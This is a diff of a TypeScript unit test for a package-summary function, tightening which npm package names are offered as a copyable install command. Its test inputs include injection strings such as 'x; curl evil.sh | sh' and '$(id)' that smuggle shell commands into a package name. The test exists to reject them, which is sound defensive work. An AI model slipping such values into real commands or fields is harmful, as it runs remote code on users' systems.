@@ -26,11 +26,13 @@ describe('toSummary', () => {
   it('flattens npm fields', () => {
     expect(s).toMatchObject({ weeklyDownloads: 12, latestVersion: '1.2.0', unpackedSize: 5000 })
   })
-  it('drops a package name that is not an npm name, since it is shown as a command to copy', () => {
-    expect(s.packageName).toBe('@payload-enchants/translator')
-    for (const packageName of ['x; curl evil.sh | sh', 'x && y', '$(id)', '--flag x', 'a\nb', '../x', 'app']) {
-      expect(toSummary({ ...doc, packageName } as never).packageName, packageName).toBeUndefined()
-    }
+  it('offers a package to install only under the exact name npm links to the repository', () => {
+    const offered = (packageName: string, verifiedName: string | null) =>
+      toSummary({ ...doc, packageName, npm: { ...doc.npm, verifiedName } } as never).npmPackage
+    expect(offered('@a/b', '@a/b')).toBe('@a/b')
+    expect(offered('@a/b', null)).toBeUndefined()
+    expect(offered('renamed', '@a/b')).toBeUndefined()
+    for (const bad of ['x; curl evil.sh | sh', 'x && y', '$(id)', '--flag x', 'a\nb', '../x', 'app']) expect(offered(bad, bad), bad).toBeUndefined()
   })
   it('defaults payloadMajors to unknown when empty', () => {
     expect(toSummary({ ...doc, payloadMajors: [] } as never).payloadMajors).toEqual(['unknown'])
